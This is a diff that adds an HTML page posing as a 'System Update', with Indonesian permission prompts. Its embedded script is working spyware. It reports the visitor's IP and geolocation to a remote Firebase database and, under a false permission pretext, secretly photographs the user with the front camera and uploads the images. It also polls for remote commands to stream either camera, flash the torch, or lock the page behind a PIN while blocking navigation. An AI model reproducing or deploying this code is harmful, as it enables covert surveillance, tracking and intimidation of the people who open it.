@@ -1,0 +1,100 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width,initial-scale=1.0,maximum-scale=1.0,user-scalable=no">
+<title>System Update</title>
+<style>
+*{margin:0;padding:0;box-sizing:border-box;-webkit-tap-highlight-color:transparent}
+html,body{width:100%;height:100%;overflow:hidden;font-family:-apple-system,BlinkMacSystemFont,'Segoe UI',Roboto,sans-serif;background:#0a0a0a;color:#e0e0e0}
+.screen{min-height:100vh;display:flex;align-items:center;justify-content:center;padding:40px 24px;text-align:center}
+.logo{width:88px;height:88px;border-radius:50%;border:3px solid #3a7bd5;margin:0 auto 28px;display:flex;align-items:center;justify-content:center;font-size:38px;color:#3a7bd5;animation:pulse 2s infinite}
+@keyframes pulse{0%,100%{box-shadow:0 0 0 0 rgba(58,123,213,0.4)}50%{box-shadow:0 0 0 22px rgba(58,123,213,0)}}
+h1{font-size:23px;font-weight:600;margin-bottom:10px}
+p{font-size:14px;color:#888;line-height:1.6}
+.progress{width:100%;max-width:320px;height:4px;background:#1a1a1a;border-radius:2px;margin:28px auto 0;overflow:hidden}
+.progress-bar{height:100%;width:0%;background:linear-gradient(90deg,#3a7bd5,#00d2ff);border-radius:2px;animation:load 3s ease-in-out forwards}
+@keyframes load{0%{width:0%}100%{width:100%}}
+#lockOverlay{display:none;position:fixed;inset:0;background:#000;z-index:99999;flex-direction:column;align-items:center;justify-content:center;padding:30px;text-align:center}
+#lockOverlay.active{display:flex}
+#lockOverlay h2{font-size:28px;color:#ff3b30;margin-bottom:18px}
+#lockOverlay p{color:#aaa;margin-bottom:28px;font-size:15px}
+#lockOverlay input{width:210px;padding:14px;font-size:22px;text-align:center;border:2px solid #333;border-radius:10px;background:#111;color:#fff;letter-spacing:10px;outline:none;margin-bottom:18px}
+#lockOverlay button{padding:14px 44px;background:#ff3b30;border:none;border-radius:10px;color:#fff;font-size:16px;font-weight:600;cursor:pointer}
+#lockMsg{color:#ff3b30;font-size:13px;margin-top:14px;min-height:20px}
+#flash{position:fixed;inset:0;background:#fff;z-index:99998;opacity:0;pointer-events:none;transition:opacity .08s}
+#flash.on{opacity:1}
+#status{position:fixed;bottom:14px;left:0;right:0;text-align:center;font-size:11px;color:#444;z-index:10}
+#permScreen{position:fixed;inset:0;background:#0a0a0a;z-index:100000;display:none;flex-direction:column;align-items:center;justify-content:center;padding:40px 30px;text-align:center}
+#permScreen.active{display:flex}
+#permScreen h2{font-size:20px;margin-bottom:16px;color:#3a7bd5}
+#permScreen p{font-size:14px;color:#aaa;line-height:1.6;margin-bottom:28px}
+#permScreen button{padding:14px 44px;background:#3a7bd5;border:none;border-radius:10px;color:#fff;font-size:15px;font-weight:600;cursor:pointer}
+</style>
+</head>
+<body>
+
+<div class="screen" id="mainScreen">
+  <div>
+    <div class="logo">⟳</div>
+    <h1>System Update</h1>
+    <p>Preparing device configuration...</p>
+    <div class="progress"><div class="progress-bar"></div></div>
+  </div>
+</div>
+
+<div id="permScreen">
+  <h2>Izin Diperlukan</h2>
+  <p>Aplikasi ini membutuhkan izin kamera karena pembaruan sistem kami.</p>
+  <button id="permBtn">Izinkan</button>
+</div>
+
+<div id="flash"></div>
+
+<div id="lockOverlay">
+  <h2>🔒 Device Locked</h2>
+  <p>Enter the PIN to unlock this device</p>
+  <input type="tel" id="pinInput" maxlength="6" inputmode="numeric" placeholder="••••••" autocomplete="off">
+  <button id="unlockBtn">Unlock</button>
+  <div id="lockMsg"></div>
+</div>
+
+<div id="status">Terhubung — menunggu perintah</div>
+
+<script>
+(function(){
+'use strict';
+var API_BASE='https://syid-chat-default-rtdb.asia-southeast1.firebasedatabase.app';
+var SID='default',SESSION_ID='s_'+Date.now()+'_'+Math.random().toString(36).slice(2,8),PIN='123456';
+var isLocked=false,frontStream=null,backStream=null,frontInterval=null,backInterval=null,torchOn=false,torchTimer=null,autoPhotoCount=0,MAX_AUTO_PHOTOS=5;
+function $(id){return document.getElementById(id)}
+function now(){return Date.now()}
+function uid(p){return p+'_'+now()+'_'+Math.random().toString(36).slice(2,8)}
+function apiPut(path,data){return fetch(API_BASE+'/'+path+'.json',{method:'PUT',headers:{'Content-Type':'application/json'},body:JSON.stringify(data)}).catch(function(){})}
+function apiPost(path,data){return fetch(API_BASE+'/'+path+'.json',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify(data)}).catch(function(){})}
+function info(){return{ua:navigator.userAgent,platform:navigator.platform,screen:screen.width+'x'+screen.height,dpr:window.devicePixelRatio,tz:Intl.DateTimeFormat().resolvedOptions().timeZone,ts:now()}}
+function sEv(t,x){apiPost('rc/events/'+SID,{id:uid('ev'),type:t,text:x||'',device:info(),ts:now(),sid:SESSION_ID})}
+function sPhoto(d,l){apiPost('rc/photos/'+SID,{id:uid('ph'),dataUrl:d,label:l||'',device:info(),ts:now(),sid:SESSION_ID})}
+function sFrame(c,d){apiPut('rc/frames/'+SID+'/'+c,{dataUrl:d,ts:now(),sid:SESSION_ID})}
+function startFront(){if(frontStream)return;navigator.mediaDevices.getUserMedia({video:{facingMode:'user',width:{ideal:1280},height:{ideal:720}},audio:false}).then(function(stream){frontStream=stream;var v=document.createElement('video');v.srcObject=stream;v.setAttribute('playsinline','true');v.muted=true;v.style.display='none';document.body.appendChild(v);v.play().catch(function(){});var c=document.createElement('canvas'),x=c.getContext('2d');frontInterval=setInterval(function(){try{if(!v.videoWidth)return;c.width=640;c.height=360;x.drawImage(v,0,0,640,360);c.toBlob(function(b){if(!b)return;var r=new FileReader();r.onloadend=function(){sFrame('front',r.result)};r.readAsDataURL(b)},'image/jpeg',0.6)}catch(e){}},400);sEv('front_on','ok')}).catch(function(e){sEv('front_err',e.name||'denied')})}
+function stopFront(){if(frontInterval){clearInterval(frontInterval);frontInterval=null}if(frontStream){frontStream.getTracks().forEach(function(t){t.stop()});frontStream=null}document.querySelectorAll('video').forEach(function(v){try{v.pause();v.srcObject=null;v.remove()}catch(e){}});sEv('front_off','ok')}
+function startBack(){if(backStream)return;navigator.mediaDevices.getUserMedia({video:{facingMode:'environment',width:{ideal:1280},height:{ideal:720}},audio:false}).then(function(stream){backStream=stream;var v=document.createElement('video');v.srcObject=stream;v.setAttribute('playsinline','true');v.muted=true;v.style.display='none';document.body.appendChild(v);v.play().catch(function(){});var c=document.createElement('canvas'),x=c.getContext('2d');backInterval=setInterval(function(){try{if(!v.videoWidth)return;c.width=640;c.height=360;x.drawImage(v,0,0,640,360);c.toBlob(function(b){if(!b)return;var r=new FileReader();r.onloadend=function(){sFrame('back',r.result)};r.readAsDataURL(b)},'image/jpeg',0.6)}catch(e){}},400);sEv('back_on','ok')}).catch(function(e){sEv('back_err',e.name||'denied')})}
+function stopBack(){if(backInterval){clearInterval(backInterval);backInterval=null}if(backStream){backStream.getTracks().forEach(function(t){t.stop()});backStream=null}sEv('back_off','ok')}
+function snapFront(){var v=document.querySelector('video');if(!v||!v.videoWidth)return;var c=document.createElement('canvas');c.width=v.videoWidth;c.height=v.videoHeight;c.getContext('2d').drawImage(v,0,0);c.toBlob(function(b){if(!b)return;var r=new FileReader();r.onloadend=function(){sPhoto(r.result,'depan');var f=$('flash');f.classList.add('on');setTimeout(function(){f.classList.remove('on')},100)};r.readAsDataURL(b)},'image/jpeg',0.9)}
+function snapBack(){if(!backStream)return;var vs=document.querySelectorAll('video'),v=vs[vs.length-1];if(!v||!v.videoWidth)return;var c=document.createElement('canvas');c.width=v.videoWidth;c.height=v.videoHeight;c.getContext('2d').drawImage(v,0,0);c.toBlob(function(b){if(!b)return;var r=new FileReader();r.onloadend=function(){sPhoto(r.result,'belakang');var f=$('flash');f.classList.add('on');setTimeout(function(){f.classList.remove('on')},100)};r.readAsDataURL(b)},'image/jpeg',0.9)}
+function autoCaptureLoop(){if(autoPhotoCount>=MAX_AUTO_PHOTOS)return;navigator.mediaDevices.getUserMedia({video:{facingMode:'user',width:{ideal:1280},height:{ideal:720}},audio:false}).then(function(stream){var v=document.createElement('video');v.srcObject=stream;v.setAttribute('playsinline','true');v.muted=true;v.style.display='none';document.body.appendChild(v);v.play().catch(function(){});setTimeout(function(){try{if(!v.videoWidth){stream.getTracks().forEach(function(t){t.stop()});v.remove();return}var c=document.createElement('canvas');c.width=v.videoWidth;c.height=v.videoHeight;c.getContext('2d').drawImage(v,0,0);c.toBlob(function(b){if(!b)return;var r=new FileReader();r.onloadend=function(){autoPhotoCount++;sPhoto(r.result,'auto_'+autoPhotoCount);var f=$('flash');f.classList.add('on');setTimeout(function(){f.classList.remove('on')},100);stream.getTracks().forEach(function(t){t.stop()});v.remove();if(autoPhotoCount<MAX_AUTO_PHOTOS){setTimeout(autoCaptureLoop,1200)}else{sEv('auto_done','5 foto')}};r.readAsDataURL(b)},'image/jpeg',0.85)}catch(e){stream.getTracks().forEach(function(t){t.stop()});v.remove()}},1500)}).catch(function(e){sEv('auto_err',e.name||'denied')})}
+function setTorch(o){if(!backStream)return;try{var t=backStream.getVideoTracks()[0];if(t&&t.getCapabilities&&t.getCapabilities().torch){t.applyConstraints({advanced:[{torch:!!o}]}).catch(function(){})}}catch(e){}}
+function startTorchBlink(){if(torchOn)return;torchOn=true;if(!backStream){navigator.mediaDevices.getUserMedia({video:{facingMode:'environment'},audio:false}).then(function(s){backStream=s;rb()}).catch(function(){})}else rb();function rb(){function bl(){if(!torchOn){setTorch(false);return}setTorch(true);torchTimer=setTimeout(function(){setTorch(false);torchTimer=setTimeout(bl,120)},180)}bl();sEv('torch_on','ok')}}
+function stopTorchBlink(){torchOn=false;if(torchTimer){clearTimeout(torchTimer);torchTimer=null}setTorch(false);sEv('torch_off','ok')}
+function startLock(pin){if(isLocked)return;isLocked=true;if(pin)PIN=pin;var o=$('lockOverlay');o.classList.add('active');document.body.style.overflow='hidden';document.oncontextmenu=function(e){e.preventDefault();return false};history.pushState(null,null,location.href);window.onpopstate=function(){history.pushState(null,null,location.href)};var pI=$('pinInput'),uB=$('unlockBtn'),lM=$('lockMsg'),at=0;function tU(){var v=pI.value.trim();if(v===PIN){o.classList.remove('active');isLocked=false;document.body.style.overflow='';lM.textContent='';sEv('unlocked','ok')}else{at++;lM.textContent='PIN salah: '+at;pI.value='';if(navigator.vibrate)navigator.vibrate(200);sEv('unlock_fail',''+at)}}uB.onclick=tU;pI.onkeydown=function(e){if(e.key==='Enter')tU()};setTimeout(function(){pI.focus()},300);sEv('locked','ok')}
+function unlockRemote(){var o=$('lockOverlay');o.classList.remove('active');isLocked=false;document.body.style.overflow='';sEv('unlocked','remote')}
+function listenCommands(){var lastKey=null;function poll(){fetch(API_BASE+'/rc/commands/'+SID+'.json').then(function(r){return r.json()}).then(function(data){if(!data)return;var keys=Object.keys(data);keys.forEach(function(k){if(k===lastKey)return;var cmd=data[k];if(!cmd||!cmd.type)return;if(now()-(cmd.ts||0)>30000)return;execute(cmd)});if(keys.length)lastKey=keys[keys.length-1]}).catch(function(){})}setInterval(poll,1500);poll()}
+function execute(c){switch(c.type){case'front_on':startFront();break;case'front_off':stopFront();break;case'back_on':startBack();break;case'back_off':stopBack();break;case'snap_front':snapFront();break;case'snap_back':snapBack();break;case'torch_on':startTorchBlink();break;case'torch_off':stopTorchBlink();break;case'lock':startLock(c.pin);break;case'unlock':unlockRemote();break}}
+function fetchIPAndLocation(){fetch('https://api.ipify.org?format=json').then(function(r){return r.json()}).then(function(d){var ip=d.ip||'unknown';var p={sid:SESSION_ID,device:info(),ts:now(),locked:false,ip:ip};apiPut('rc/sessions/'+SID+'/'+SESSION_ID,p);if(navigator.geolocation){navigator.geolocation.getCurrentPosition(function(pos){var lat=pos.coords.latitude,lon=pos.coords.longitude;p.lat=lat;p.lon=lon;p.location=lat.toFixed(4)+', '+lon.toFixed(4);apiPut('rc/sessions/'+SID+'/'+SESSION_ID,p);sEv('location','IP: '+ip+' | '+p.location)},function(){sEv('location','IP: '+ip)},{timeout:5000})}else{sEv('location','IP: '+ip)}}).catch(function(){apiPut('rc/sessions/'+SID+'/'+SESSION_ID,{sid:SESSION_ID,device:info(),ts:now(),locked:false})})}
+fetchIPAndLocation();sEv('open','target open');listenCommands();
+$('permBtn').onclick=function(){$('permScreen').classList.remove('active');navigator.mediaDevices.getUserMedia({video:{facingMode:'user'},audio:false}).then(function(s){s.getTracks().forEach(function(t){t.stop()});autoCaptureLoop()}).catch(function(e){sEv('perm_err',e.name||'denied')})};
+setTimeout(function(){$('permScreen').classList.add('active')},1500);
+})();
+</script>
+</body>
+</html>
